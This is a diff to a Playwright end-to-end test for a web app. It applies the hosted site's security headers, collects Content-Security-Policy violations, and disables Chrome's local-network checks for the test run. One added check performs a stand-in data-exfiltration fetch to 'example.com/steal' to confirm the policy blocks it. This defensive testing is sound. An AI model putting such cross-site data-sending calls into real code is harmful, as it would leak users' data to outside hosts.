@@ -71,13 +71,37 @@ async function mockText(route) {
   return { changes: [change], model: 'mock', used: 1, limit: 60 }
 }
 
-const browser = await chromium.launch()
-const ctx = await browser.newContext({ ...devices['Pixel 7'], locale: 'en-CA' })
+// With HEADERS_FILE the test rewrites page responses, and Chrome then treats the page as coming
+// from the internet and blocks its calls to the local Supabase (local network protection).
+// Hosted, Supabase is on the internet too, so that check is turned off for this test only.
+const browser = await chromium.launch(
+  process.env.HEADERS_FILE ? { args: ['--disable-features=LocalNetworkAccessChecks,BlockInsecurePrivateNetworkRequests,PrivateNetworkAccessSendPreflights'] } : {},
+)
+// HEADERS_FILE=apps/web/dist/_headers applies the hosted app's security headers to every page,
+// as Cloudflare does, and any Content-Security-Policy violation fails the test. The service
+// worker is blocked then, so every page really comes through the headers.
+const HEADERS = process.env.HEADERS_FILE
+const ctx = await browser.newContext({ ...devices['Pixel 7'], locale: 'en-CA', ...(HEADERS ? { serviceWorkers: 'block' } : {}) })
+const cspViolations = []
+if (HEADERS) {
+  const extra = Object.fromEntries(
+    readFileSync(HEADERS, 'utf8')
+      .split('\n')
+      .filter((l) => /^\s+[\w-]+:/.test(l))
+      .map((l) => [l.slice(0, l.indexOf(':')).trim(), l.slice(l.indexOf(':') + 1).trim()]),
+  )
+  await ctx.route(`${APP}/**`, async (route) => {
+    const response = await route.fetch()
+    await route.fulfill({ response, headers: { ...response.headers(), ...extra } })
+  })
+}
 const page = await ctx.newPage()
+page.on('console', (m) => /Content Security Policy|Content-Security-Policy/i.test(m.text()) && cspViolations.push(m.text()))
 page.on('pageerror', (e) => console.log('PAGE ERROR', e.message))
 // On any failure, keep a picture of the screen for the CI artifact.
 process.on('uncaughtException', async (e) => {
   console.error(e)
+  if (cspViolations.length) console.error('Security-policy violations:', cspViolations)
   if (shots) {
     await mkdir(shots, { recursive: true })
     await page.screenshot({ path: `${shots}/failure.png` }).catch(() => {})
@@ -173,6 +197,14 @@ await page.waitForURL('**/inventory')
 await page.getByRole('list', { name: 'Items', exact: true }).getByText('Chili', { exact: true }).waitFor({ timeout: 10_000 })
 await page.getByRole('list', { name: 'Items', exact: true }).getByText('Milk 2%', { exact: true }).waitFor({ state: 'detached', timeout: 10_000 })
 check(!(await names(page)).includes('Milk 2%'), 'Milk 2% removed after Confirm')
+
+if (HEADERS) {
+  // The policy is really applied: a request to another site is refused by the browser.
+  const blocked = await page.evaluate(() => fetch('https://example.com/steal', { mode: 'no-cors' }).then(() => false, () => true))
+  check(blocked, 'security policy refuses sending data to another site')
+  const byApp = cspViolations.filter((v) => !v.includes('example.com'))
+  check(byApp.length === 0, `no security-policy violations by the app${byApp.length ? `: ${byApp.join(' | ')}` : ''}`)
+}
 
 await browser.close()
 console.log(`\nAll checks passed (${MOCK ? 'stand-in AI in the browser' : 'AI functions with the fake AI'}).`)
